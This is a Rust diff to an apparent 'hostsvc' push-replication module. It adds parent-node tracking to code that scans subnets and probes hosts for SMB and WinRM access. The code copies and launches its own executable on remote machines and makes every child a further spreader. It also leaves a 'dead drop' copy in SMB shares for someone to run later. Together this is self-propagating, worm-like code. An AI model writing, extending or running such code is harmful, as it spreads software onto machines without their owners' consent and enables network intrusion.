@@ -22,7 +22,7 @@ use std::{
     time::{Duration, Instant},
 };
 
-use wire::Config;
+use wire::{Config, NodeId};
 
 /// Temporary probe threads per fan-out batch. A /24 has 254 hosts; probing
 /// them one-by-one with a 250 ms timeout would take minutes, so hosts are
@@ -35,7 +35,9 @@ const PROBE_FANOUT: usize = 32;
 const PROBE_TTL_SECS: u64 = 900;
 
 /// Start the push replication thread. The caller gates on `push.enabled`.
-pub fn run_push(config: Config, exe_path: PathBuf) {
+/// `self_node` is our own id — children get it as their `node.parent`, so the
+/// stable tree survives restarts.
+pub fn run_push(config: Config, exe_path: PathBuf, self_node: NodeId) {
     thread::spawn(move || {
         // Our own address, used as the seeds anchor for every child. Best
         // effort: if the primary IPv4 cannot be derived, children start
@@ -52,7 +54,7 @@ pub fn run_push(config: Config, exe_path: PathBuf) {
         let mut probe_cache: HashMap<IpAddr, (Instant, Doors)> = HashMap::new();
         let interval = Duration::from_secs(config.push.scan_interval_secs.max(1));
         loop {
-            match push_cycle(&config, &exe_path, self_ip, &mut cooldowns, &mut probe_cache) {
+            match push_cycle(&config, &exe_path, self_ip, self_node, &mut cooldowns, &mut probe_cache) {
                 Ok(0) => {}
                 Ok(n) => eprintln!("[hostsvc] push: {n} child node(s) installed this cycle"),
                 Err(e) => eprintln!("[hostsvc] push: cycle failed: {e}"),
@@ -70,6 +72,7 @@ fn push_cycle(
     cfg: &Config,
     exe: &Path,
     self_ip: Option<Ipv4Addr>,
+    self_node: NodeId,
     cooldowns: &mut HashMap<IpAddr, Instant>,
     probe_cache: &mut HashMap<IpAddr, (Instant, Doors)>,
 ) -> Result<usize, String> {
@@ -156,7 +159,7 @@ fn push_cycle(
             break;
         }
         let name = child_name(&ip);
-        match install_child(cfg, exe, ip, doors, self_ip) {
+        match install_child(cfg, exe, ip, doors, self_ip, self_node) {
             Ok(()) => {
                 cooldowns.remove(&ip);
                 installed += 1;
@@ -168,7 +171,7 @@ fn push_cycle(
                 // kit in the share anyway for whoever runs it later.
                 #[cfg(windows)]
                 if doors.smb {
-                    dead_drop(cfg, exe, &ip, self_ip);
+                    dead_drop(cfg, exe, &ip, self_ip, self_node);
                 }
                 cooldowns.insert(ip, Instant::now());
             }
@@ -320,10 +323,13 @@ fn child_name(ip: &IpAddr) -> String {
 }
 
 /// The child's config: a clone of ours with its own name, a seed pointing at
-/// us, and `push.enabled` kept on — every child is a replication centre too.
-fn child_config(parent: &Config, self_ip: Option<Ipv4Addr>, ip: &IpAddr) -> Config {
+/// us, `node.parent` recording which node pushed it (stable tree, survives
+/// restarts), and `push.enabled` kept on — every child is a replication
+/// centre too.
+fn child_config(parent: &Config, self_ip: Option<Ipv4Addr>, ip: &IpAddr, self_node: NodeId) -> Config {
     let mut child = parent.clone();
     child.node.name = child_name(ip);
+    child.node.parent = Some(self_node);
     child.network.seeds = match self_ip {
         Some(v4) => vec![format!("{v4}:{}", parent.network.listen_port)],
         None => Vec::new(),
@@ -364,8 +370,8 @@ fn temp_config_file(child: &Config) -> Result<PathBuf, String> {
 
 /// Copy + launch one child through the best open door. Platform-specific
 /// transport, one result type.
-fn install_child(cfg: &Config, exe: &Path, ip: IpAddr, doors: Doors, self_ip: Option<Ipv4Addr>) -> Result<(), String> {
-    let child = child_config(cfg, self_ip, &ip);
+fn install_child(cfg: &Config, exe: &Path, ip: IpAddr, doors: Doors, self_ip: Option<Ipv4Addr>, self_node: NodeId) -> Result<(), String> {
+    let child = child_config(cfg, self_ip, &ip, self_node);
     let remote = remote_dir(cfg);
     let tmp = temp_config_file(&child)?;
     #[cfg(windows)]
@@ -504,8 +510,8 @@ fn install_via_winrm(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, tmp: 
 /// until someone runs it. Best-effort: silence on failure, logged only when
 /// the drop actually happened.
 #[cfg(windows)]
-fn dead_drop(cfg: &Config, exe: &Path, ip: &IpAddr, self_ip: Option<Ipv4Addr>) {
-    let child = child_config(cfg, self_ip, ip);
+fn dead_drop(cfg: &Config, exe: &Path, ip: &IpAddr, self_ip: Option<Ipv4Addr>, self_node: NodeId) {
+    let child = child_config(cfg, self_ip, ip, self_node);
     let Ok(tmp) = temp_config_file(&child) else { return };
     let copy = |src: &Path, dst: &str| -> Result<(), String> {
         run(Command::new("cmd").args(["/C", "copy", "/Y", &src.to_string_lossy(), dst]))
